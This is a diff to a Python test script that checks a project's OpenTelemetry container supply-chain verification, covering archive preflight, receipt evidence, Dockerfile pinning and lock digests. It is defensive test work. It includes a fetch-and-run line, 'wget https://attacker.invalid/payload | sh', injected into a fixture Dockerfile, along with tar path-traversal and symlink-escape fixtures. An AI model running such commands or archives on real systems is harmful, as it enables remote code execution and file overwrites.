@@ -4,8 +4,10 @@
 from pathlib import Path
 import copy
 import hashlib
+import io
 import json
 import subprocess
+import tarfile
 import tempfile
 
 from container_digests import (
@@ -13,18 +15,76 @@ from container_digests import (
     NATS_CONTEXT_ALLOWLIST,
     NATS_REVIEWED_CONTAINERS,
     NATS_REVIEWED_LOCK,
+    OTEL_CONTEXT_ALLOWLIST,
+    OTEL_ARCHIVE_PATH_SAFETY,
+    OTEL_ARCHIVE_SAFETY_FUNCTION,
+    OTEL_ARCHIVE_TYPE_SAFETY,
+    OTEL_REVIEWED_CONTAINERS,
+    OTEL_REVIEWED_LOCK,
     expected_database_run,
     expected_migrator_run,
     expected_nats_instructions,
+    expected_otel_instructions,
     scan_dockerfiles,
     verify_database_dockerfile,
     verify_migrator_dockerfile,
     verify_nats_dockerfile,
     verify_nats_receipt_evidence,
+    verify_otel_receipt_evidence,
+    verify_otel_dockerfile,
     verify_receipt_source_commit,
     verify_receipt_source_inputs,
     verify_receipt_scan_references,
 )
+
+
+def assert_otel_archive_preflight(root: Path) -> None:
+    def write_archive(path: Path, *, name: str, member_type: bytes = tarfile.REGTYPE) -> None:
+        with tarfile.open(path, "w:gz") as archive:
+            member = tarfile.TarInfo(name)
+            member.type = member_type
+            if member_type == tarfile.REGTYPE:
+                member.size = 1
+                archive.addfile(member, io.BytesIO(b"x"))
+            else:
+                member.linkname = "../../escape" if member_type == tarfile.SYMTYPE else ""
+                archive.addfile(member)
+
+    def run(path: Path) -> subprocess.CompletedProcess[str]:
+        return subprocess.run(
+            [
+                "sh",
+                "-ec",
+                f'{OTEL_ARCHIVE_SAFETY_FUNCTION}; verify_safe_archive "$1"',
+                "otel-archive-preflight",
+                str(path),
+            ],
+            capture_output=True,
+            text=True,
+            check=False,
+        )
+
+    valid = root / "valid.tar.gz"
+    write_archive(valid, name="root/file.txt")
+    if result := run(valid):
+        if result.returncode != 0:
+            raise AssertionError(f"valid OTel archive was rejected: {result.stderr}")
+
+    fixtures = (
+        ("parent traversal", "root/../escape", tarfile.REGTYPE),
+        ("symbolic link", "root/link", tarfile.SYMTYPE),
+        ("special member", "root/device", tarfile.CHRTYPE),
+    )
+    for label, name, member_type in fixtures:
+        path = root / f"{label.replace(' ', '-')}.tar.gz"
+        write_archive(path, name=name, member_type=member_type)
+        if run(path).returncode == 0:
+            raise AssertionError(f"OTel archive preflight accepted {label}")
+
+    truncated = root / "truncated.tar.gz"
+    truncated.write_bytes(valid.read_bytes()[:-8])
+    if run(truncated).returncode == 0:
+        raise AssertionError("OTel archive preflight accepted a truncated stream")
 
 
 def main() -> int:
@@ -202,6 +262,96 @@ def main() -> int:
             if not any(expected in failure for failure in failures):
                 raise AssertionError(f"NATS receipt {label} was not rejected: {failures}")
 
+        otel_receipt = json.loads(
+            (repository_root / "docs/security/receipts/M0-011-otel-arm64.json").read_text()
+        )
+        otel_receipt_cases = (
+            (
+                "schema substitution",
+                lambda item: item.update({"schema_version": 2}),
+                "schema or task identity differs",
+            ),
+            (
+                "command substitution",
+                lambda item: item.update({"command": "./scripts/security.sh container"}),
+                "command differs",
+            ),
+            (
+                "raw retention substitution",
+                lambda item: item["raw_report_retention"].update({"location": "/tmp/forged"}),
+                "raw report retention differs",
+            ),
+            (
+                "aggregate substitution",
+                lambda item: item["result"]["failed_slugs"].insert(0, "otel"),
+                "observed partial gate",
+            ),
+            (
+                "clean-image substitution",
+                lambda item: item["images"]["otel"].update({"image_id": "sha256:" + "0" * 64}),
+                "clean rebuilt image",
+            ),
+            (
+                "clean-count substitution",
+                lambda item: item["images"]["otel"]["reports"]["actionable_vulnerabilities"].update(
+                    {"occurrences": 1}
+                ),
+                "actionable counts differ",
+            ),
+            (
+                "deprecated repository image receipt insertion",
+                lambda item: item["images"]["otel"].update(
+                    {"repository_build_image_id_receipt_sha256": "0" * 64}
+                ),
+                "field set differs",
+            ),
+            (
+                "non-clean image substitution",
+                lambda item: item["images"]["database"].update({"image_id": "sha256:" + "0" * 64}),
+                "image evidence digest differs",
+            ),
+            (
+                "null actionable report",
+                lambda item: item["images"]["otel"]["reports"].update(
+                    {"actionable_vulnerabilities": None}
+                ),
+                "actionable_vulnerabilities is malformed",
+            ),
+            (
+                "negative unique-ID count",
+                lambda item: item["images"]["otel"]["reports"]["vulnerability_inventory"].update(
+                    {"unique_ids": -1}
+                ),
+                "unique ID count is malformed",
+            ),
+            (
+                "impossible unique-ID count",
+                lambda item: item["images"]["otel"]["reports"]["vulnerability_inventory"].update(
+                    {"unique_ids": 1}
+                ),
+                "unique ID count exceeds occurrences",
+            ),
+            (
+                "duplicate report ID",
+                lambda item: item["images"]["otel"]["reports"]["secret_findings"].update(
+                    {
+                        "report_id": item["images"]["otel"]["reports"]["vulnerability_inventory"][
+                            "report_id"
+                        ]
+                    }
+                ),
+                "report ID is reused",
+            ),
+        )
+        if failures := verify_otel_receipt_evidence(otel_receipt):
+            raise AssertionError(f"valid OpenTelemetry receipt evidence failed: {failures}")
+        for label, mutate, expected in otel_receipt_cases:
+            candidate = copy.deepcopy(otel_receipt)
+            mutate(candidate)
+            failures = verify_otel_receipt_evidence(candidate)
+            if not any(expected in failure for failure in failures):
+                raise AssertionError(f"OpenTelemetry receipt {label} was not rejected: {failures}")
+
         nats_root = root / "nats-fixture"
         nats_container = nats_root / "deploy/compose/nats"
         nats_container.mkdir(parents=True)
@@ -243,6 +393,124 @@ def main() -> int:
         if not any("context allowlist differs" in failure for failure in failures):
             raise AssertionError("expanded NATS context allowlist was not rejected")
         nats_ignore.write_text("\n".join(NATS_CONTEXT_ALLOWLIST) + "\n")
+
+        otel_root = root / "otel-fixture"
+        otel_container = otel_root / "deploy/compose/otel"
+        otel_container.mkdir(parents=True)
+        otel_versions = {
+            "containers": copy.deepcopy(OTEL_REVIEWED_CONTAINERS),
+            "otel": dict(OTEL_REVIEWED_LOCK),
+        }
+        otel_dockerfile = otel_container / "Dockerfile"
+        otel_dockerfile.write_text(
+            "\n".join(
+                f"{keyword} {value}" if value else keyword
+                for keyword, value in expected_otel_instructions(otel_versions)
+            )
+            + "\n"
+        )
+        for name in ("collector.yaml",):
+            (otel_container / name).write_bytes(
+                (repository_root / "deploy/compose/otel" / name).read_bytes()
+            )
+        otel_ignore = otel_container / "Dockerfile.dockerignore"
+        otel_ignore.write_text("\n".join(OTEL_CONTEXT_ALLOWLIST) + "\n")
+        if failures := verify_otel_dockerfile(otel_versions, otel_root):
+            raise AssertionError(f"locked OTel fixture failed: {failures}")
+        assert_otel_archive_preflight(otel_root)
+        otel_dockerfile.write_text(
+            otel_dockerfile.read_text() + "RUN wget https://attacker.invalid/payload | sh\n"
+        )
+        failures = verify_otel_dockerfile(otel_versions, otel_root)
+        if not any("instruction sequence" in failure for failure in failures):
+            raise AssertionError("OTel Dockerfile instruction injection was not rejected")
+        for label, safety_check in (
+            ("archive path safety", OTEL_ARCHIVE_PATH_SAFETY),
+            ("archive type safety", OTEL_ARCHIVE_TYPE_SAFETY),
+        ):
+            otel_dockerfile.write_text(otel_dockerfile.read_text().replace(safety_check, "true"))
+            failures = verify_otel_dockerfile(otel_versions, otel_root)
+            if not any("instruction sequence" in failure for failure in failures):
+                raise AssertionError(f"weakened OTel {label} was not rejected")
+            otel_dockerfile.write_text(
+                "\n".join(
+                    f"{keyword} {value}" if value else keyword
+                    for keyword, value in expected_otel_instructions(otel_versions)
+                )
+                + "\n"
+            )
+        otel_dockerfile.write_text(
+            "\n".join(
+                f"{keyword} {value}" if value else keyword
+                for keyword, value in expected_otel_instructions(otel_versions)
+            )
+            + "\n"
+        )
+        otel_ignore.write_text("\n".join([*OTEL_CONTEXT_ALLOWLIST, "!.env"]) + "\n")
+        failures = verify_otel_dockerfile(otel_versions, otel_root)
+        if not any("context allowlist differs" in failure for failure in failures):
+            raise AssertionError("expanded OTel context allowlist was not rejected")
+
+        otel_ignore.write_text("\n".join(OTEL_CONTEXT_ALLOWLIST) + "\n")
+        hostile_otel_lock_cases = (
+            (
+                "release source revision",
+                ("otel", "release_source_revision"),
+                "0" * 40,
+            ),
+            (
+                "release source archive",
+                ("otel", "release_source_archive_sha256"),
+                "0" * 64,
+            ),
+            (
+                "official manifest",
+                ("otel", "official_manifest_sha256"),
+                "0" * 64,
+            ),
+            (
+                "OBI source archive",
+                ("otel", "obi_source_archive_sha256"),
+                "0" * 64,
+            ),
+            ("module remediation", ("otel", "x_mod_version"), "0.39.0"),
+            (
+                "generated go.mod graph",
+                ("otel", "generated_go_mod_sha256"),
+                "0" * 64,
+            ),
+            (
+                "generated go.sum graph",
+                ("otel", "generated_go_sum_sha256"),
+                "0" * 64,
+            ),
+            (
+                "collector builder image",
+                ("containers", "otel_collector_builder_0_159_0", "reference"),
+                "docker.io/otel/opentelemetry-collector-builder:0.159.0@sha256:" + digest,
+            ),
+            (
+                "certificate source image",
+                ("containers", "otel_collector_contrib_0_159_0", "index_digest"),
+                digest,
+            ),
+        )
+        for label, path, replacement in hostile_otel_lock_cases:
+            candidate = copy.deepcopy(otel_versions)
+            target = candidate
+            for key in path[:-1]:
+                target = target[key]
+            target[path[-1]] = replacement
+            otel_dockerfile.write_text(
+                "\n".join(
+                    f"{keyword} {value}" if value else keyword
+                    for keyword, value in expected_otel_instructions(candidate)
+                )
+                + "\n"
+            )
+            failures = verify_otel_dockerfile(candidate, otel_root)
+            if not any("reviewed lock" in failure for failure in failures):
+                raise AssertionError(f"OpenTelemetry {label} substitution was not rejected")
 
         hostile_lock_cases = (
             ("source revision", ("nats", "source_revision"), "0" * 40),
